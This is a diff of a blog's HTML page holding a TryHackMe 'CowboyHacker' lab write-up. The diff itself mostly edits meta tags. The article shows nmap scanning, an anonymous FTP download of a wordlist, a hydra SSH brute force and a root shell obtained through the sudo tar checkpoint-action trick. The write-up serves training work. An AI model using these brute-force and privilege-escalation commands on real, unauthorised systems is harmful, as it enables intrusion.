@@ -4,7 +4,20 @@
   <meta charset="utf-8" />
   <meta name="viewport" content="width=device-width,initial-scale=1" />
   <title>CowboyHacker (TryHackMe) — Writeup | SVFEAR</title>
-  <meta name="description" content="TryHackMe CowboyHacker / bounty_hacker writeup — notes, commands, screenshots, and lessons."/>
+<meta name="description" content="TryHackMe CowboyHacker: recon, POP3 exploitation, credential cracking and privilege escalation, kept as notes rather than a spoiler.">
+<link rel="canonical" href="https://svfear.github.io/cyberseeker/cowboyhacker.html">
+<meta property="og:site_name" content="Ahmed Mahmoud (svfear)">
+<meta property="og:title" content="CowboyHacker (TryHackMe) — Writeup">
+<meta property="og:description" content="TryHackMe CowboyHacker: recon, POP3 exploitation, credential cracking and privilege escalation, kept as notes rather than a spoiler.">
+<meta property="og:image" content="https://svfear.github.io/cyberseeker/og-card.png?v=39914ea487">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta property="og:url" content="https://svfear.github.io/cyberseeker/cowboyhacker.html">
+<meta property="og:type" content="article">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="CowboyHacker (TryHackMe) — Writeup">
+<meta name="twitter:description" content="TryHackMe CowboyHacker: recon, POP3 exploitation, credential cracking and privilege escalation, kept as notes rather than a spoiler.">
+<meta name="twitter:image" content="https://svfear.github.io/cyberseeker/og-card.png?v=39914ea487">
   <style>
     :root{
       --bg:#07130b;
@@ -112,7 +125,6 @@
   </style>
   <!-- Article theme: matches the main site palette -->
   <!-- Shared interactions: scroll progress, section tracking, reveals, counters, copy controls, and write-up search/filters -->
-
 <!-- ===== SVFEAR REBRAND PREVIEW LAYER ===== -->
 <style id="svfear-brand">
 .nav-logo,.site-bar-logo,.foot-brand{display:inline-flex;align-items:center;gap:.6rem;letter-spacing:.16em;font-weight:700}
@@ -132,22 +144,10 @@
   <link rel="icon" type="image/png" sizes="192x192" href="favicon-192.png">
   <link rel="apple-touch-icon" href="apple-touch-icon.png">
   <link rel="manifest" href="manifest.json">
-  <link rel="canonical" href="https://svfear.github.io/cyberseeker/cowboyhacker.html">
   <script type="application/ld+json">{"@context":"https://schema.org","@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://svfear.github.io/cyberseeker/"},{"@type":"ListItem","position":2,"name":"Write-ups","item":"https://svfear.github.io/cyberseeker/writeups.html"},{"@type":"ListItem","position":3,"name":"CowboyHacker (TryHackMe) — Writeup","item":"https://svfear.github.io/cyberseeker/cowboyhacker.html"}]}</script>
 <link rel="stylesheet" href="fonts.css">
 <link rel="stylesheet" href="article.css">
 <link rel="stylesheet" href="v2.css">
-<meta property="og:title" content="CowboyHacker (TryHackMe) — Writeup | SVFEAR">
-<meta property="og:description" content="TryHackMe CowboyHacker / bounty_hacker writeup — notes, commands, screenshots, and lessons. Last updated 22 Dec 2026.">
-<meta property="og:image" content="https://svfear.github.io/cyberseeker/og-image.jpg?v=a6da8c3fe6">
-<meta property="og:image:width" content="1200">
-<meta property="og:image:height" content="630">
-<meta property="og:url" content="https://svfear.github.io/cyberseeker/cowboyhacker.html">
-<meta property="og:type" content="website">
-<meta name="twitter:card" content="summary_large_image">
-<meta name="twitter:title" content="CowboyHacker (TryHackMe) — Writeup | SVFEAR">
-<meta name="twitter:description" content="TryHackMe CowboyHacker / bounty_hacker writeup — notes, commands, screenshots, and lessons. Last updated 22 Dec 2026.">
-<meta name="twitter:image" content="https://svfear.github.io/cyberseeker/og-image.jpg?v=a6da8c3fe6">
 <link rel="stylesheet" href="nav.css">
 </head>
 <body>
@@ -201,7 +201,6 @@
     <a target="_blank" rel="noopener noreferrer" class="bar-cv" href="resume.pdf">CV</a>
   </div>
 </header>
-
 <main class="wrap">
   <div class="art-top">
     <p class="crumb"><a href="writeups.html">Write-ups</a><span>/</span>TryHackMe</p>
@@ -216,7 +215,6 @@
       <div><dt>Evidence</dt><dd>Screenshots</dd></div>
     </dl>
   </div>
-
   <div class="art-layout">
     <aside class="toc" id="toc" aria-label="Contents"></aside>
     <article class="art-body">
@@ -228,22 +226,17 @@
         
       </div>
     </header>
-
     
-
     <section id="nmap" class="card">
       <h2>Nmap</h2>
       <p>I ran a full service scan with default scripts and version detection:</p>
-
       <pre><code>nmap -sV -sS -sC 10.10.16.96 -oA bounty_hacker</code></pre>
-
       <p>The site itself:</p>
       <div class="img-wrap">
         <!-- Upload this file to /assets/cowboyhacker/ and keep the filename -->
         <img class="screenshot" src="assets/cowboyhacker.png" alt="nmap screenshot">
       </div>
     </section>
-
     <section id="results" class="card">
       <h2>Results</h2>
       <p>Port/service summary from Nmap:</p>
@@ -268,10 +261,8 @@
 80/tcp open  http    Apache httpd 2.4.41 ((Ubuntu))
 Service Info: OSs: Unix, Linux; CPE: cpe:/o:linux:linux_kernel
 </code></pre>
-
       <p><strong>Key findings:</strong> FTP (21) with anonymous access, SSH (22), HTTP (80). I checked the website and it only contained an image — so I moved to FTP enumeration.</p>
     </section>
-
     <section id="ftp" class="card">
       <h2>Enumerate FTP</h2>
       <p>Connect and list files:</p>
@@ -280,36 +271,28 @@ Connected to 10.10.16.96.
 220 (vsFTPd 3.0.5)
 Name (10.10.16.96:svfear): anonymous
 </code></pre>
-
       <p>Directory listing showed two interesting files:</p>
       <pre><code>-rw-rw-r--    1 ftp      ftp           418 Jun 07  2020 locks.txt
 -rw-rw-r--    1 ftp      ftp            68 Jun 07  2020 task.txt
 </code></pre>
-
       <p>I downloaded both:</p>
       <pre><code>ftp> get locks.txt
 ftp> get task.txt
 </code></pre>
-
       <div class="img-wrap">
         <img class="screenshot" src="assets/wordlist.png" alt="ftp listing screenshot">
       </div>
-
       <p>Notes: <em>task.txt</em> contained <code>lin</code> (interpreted as a username) and <em>locks.txt</em> looked like a password wordlist — so I tried an SSH brute-force.</p>
     </section>
-
     <section id="hydra" class="card">
       <h2>Hydra — brute force SSH</h2>
       <p>Used <code>hydra</code> with <code>lin</code> and the retrieved wordlist:</p>
       <pre><code>hydra -l lin -P locks.txt 10.10.16.96 ssh</code></pre>
-
       <div class="img-wrap">
         <img class="screenshot" src="assets/ssh.png" alt="hydra screenshot">
       </div>
-
       <p><strong>Result:</strong> Password found — <code>[redacted]</code></p>
     </section>
-
     <section id="ssh" class="card">
       <h2>SSH access — user lin</h2>
       <p>Login and check files:</p>
@@ -317,10 +300,8 @@ ftp> get task.txt
 lin@ip-10-10-16-96:~/Desktop$ ls
 user.txt
 </code></pre>
-
       <p>Obtained <code>user.txt</code> on the Desktop.</p>
     </section>
-
     <section id="priv-esc" class="card">
       <h2>Privilege Escalation</h2>
       <p>Check sudo permissions:</p>
@@ -328,35 +309,27 @@ user.txt
 [sudo] password for lin: 
 Matching Defaults entries for lin on ip-10-10-16-96:
     env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin
-
 User lin may run the following commands on ip-10-16-96:
     (root) /bin/tar
 </code></pre>
-
       <p>That means <code>lin</code> can run <code>/bin/tar</code> as root. I checked <a target="_blank" rel="noopener noreferrer" href="https://gtfobins.github.io">GTFOBins</a> for <code>tar</code> and used the known technique to spawn a shell as root:</p>
       <pre><code>sudo tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh</code></pre>
-
       <div class="img-wrap">
         <img class="screenshot" src="assets/privesc.png" alt="root shell via tar screenshot">
       </div>
-
       <p>After that I changed directory to <code>/root</code> and listed files.</p>
     </section>
-
     <section id="root" class="card">
       <h2>Root</h2>
       <pre><code># cd /root
 # ls
 root.txt  snap
 </code></pre>
-
       <div class="img-wrap">
         <img class="screenshot" src="assets/done.png" alt="root.txt screenshot">
       </div>
-
       <p>Root flag located at <code>/root/root.txt</code>.</p>
     </section>
-
     <section class="card">
       <h2>Command Card (copyable)</h2>
       <div class="commands">
@@ -380,7 +353,6 @@ get task.txt</code></pre>
         </div>
       </div>
     </section>
-
     <section id="references" class="card">
       <h2>References & notes</h2>
       <ul>
@@ -395,14 +367,12 @@ get task.txt</code></pre>
     </section>
     </article>
   </div>
-
   <div class="art-end">
     <a class="btn" href="information-gathering-web-skill-assessment.html">&larr; Information Gathering</a>
     <a class="btn pri" href="fowsniff.html">FowSniff &rarr;</a>
     <span class="sp"></span>
     <a class="btn" href="index.html#contact">Contact</a>
   </div>
-
   <footer class="foot">
       <p class="stamp">Last updated <time datetime="2026-12-22">22 Dec 2026</time></p>
     <span>&copy; 2026 Ahmed Mahmoud</span>
@@ -411,7 +381,6 @@ get task.txt</code></pre>
     <span class="sp"><button class="kbtn" type="button" data-cmdk><kbd>&#8984;K</kbd> search</button></span>
   </footer>
 </main>
-
 <button class="up" type="button" aria-label="Back to top">&#8593;</button>
 <script src="v2.js" defer></script>
 </body>
